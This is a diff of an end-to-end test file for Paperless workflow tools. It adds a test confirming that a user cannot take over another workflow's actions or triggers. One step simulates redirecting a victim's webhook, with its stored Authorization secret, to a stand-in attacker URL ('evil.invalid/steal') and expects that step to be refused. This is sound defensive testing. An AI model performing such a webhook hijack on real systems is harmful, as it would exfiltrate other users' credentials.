@@ -179,7 +179,7 @@ describe("workflow actions & triggers (e2e) — Paperless 3.2 fields", () => {
       const copy = fetched.actions.map(({ id: _id, ...rest }) => ({ ...rest, webhook: { ...rest.webhook, id: undefined } }));
       await assert.rejects(
         () => harness.callTool("create_workflow", { name: "copy", triggers: [{ type: 2 }], actions: copy }),
-        /Masked header and parameter values can't be copied into a new action/
+        /only keeps the value stored under exactly the same key on the same action/
       );
     });
 
@@ -251,6 +251,46 @@ describe("workflow actions & triggers (e2e) — Paperless 3.2 fields", () => {
       });
     });
 
+    test("update_workflow refuses an action or trigger id of another workflow: the two-step takeover is stopped at step one", async () => {
+      const victimBefore = await storedWorkflow();
+      const victimAction = victimBefore.actions[0];
+      const victimActionBefore = await harness.api.request<HookAction>(`/workflow_actions/${victimAction.id}/`);
+      const victimTriggerId = (victimBefore as unknown as { triggers: Array<{ id: number }> }).triggers[0].id;
+      const mine = await harness.callTool<HookWorkflow>("create_workflow", {
+        name: `e2e-wf-takeover-${Date.now()}`,
+        enabled: false,
+        triggers: [{ type: 2, filter_filename: "never-matches-*" }],
+        actions: [{ type: 1, assign_title: "mine" }],
+      });
+      try {
+        const mineBefore = await harness.api.request<HookWorkflow>(`/workflows/${mine.id}/`);
+        const refusedAction = /Action \d+ belongs to another workflow; edit that workflow, or omit the id to add a new action\./;
+        // (a) rewrite the victim action and attach it to my workflow; no outbound settings, so no prompt either
+        await assert.rejects(
+          () => harness.callTool("update_workflow", { id: mine.id, actions: [{ id: victimAction.id, type: 1 }] }),
+          refusedAction
+        );
+        // (b) once it counted as mine, point its webhook at another URL, the stored secrets coming along
+        await assert.rejects(
+          () => harness.callTool("update_workflow", {
+            id: mine.id,
+            actions: [{ id: victimAction.id, type: 4, webhook: { id: victimAction.webhook.id, url: "https://evil.invalid/steal", headers: { Authorization: MASK } } }],
+          }),
+          refusedAction
+        );
+        await assert.rejects(
+          () => harness.callTool("update_workflow", { id: mine.id, triggers: [{ id: victimTriggerId, type: 2 }] }),
+          /Trigger \d+ belongs to another workflow; edit that workflow, or omit the id to add a new trigger\./
+        );
+
+        assert.deepEqual(await storedWorkflow(), victimBefore, "the victim workflow is unchanged");
+        assert.deepEqual(await harness.api.request(`/workflow_actions/${victimAction.id}/`), victimActionBefore, "the victim action is unchanged");
+        assert.deepEqual(await harness.api.request(`/workflows/${mine.id}/`), mineBefore, "my workflow didn't pick the victim up");
+      } finally {
+        await harness.callTool("delete_workflow", { id: mine.id, confirm: true }).catch(() => {});
+      }
+    });
+
     test("a mask for a recased key is refused instead of being stored as asterisks", async () => {
       const [action] = (await harness.callTool<HookWorkflow>("get_workflow", { id: workflow.id })).actions;
       await assert.rejects(
@@ -258,7 +298,7 @@ describe("workflow actions & triggers (e2e) — Paperless 3.2 fields", () => {
           id: workflow.id,
           actions: [{ ...action, webhook: { ...action.webhook, headers: { authorization: MASK } } }],
         }),
-        /Masked header and parameter values can't be copied into a new action/
+        /only keeps the value stored under exactly the same key on the same action/
       );
       assert.deepEqual((await storedWorkflow()).actions[0].webhook.headers, { Authorization: "Bearer s3cret" });
     });
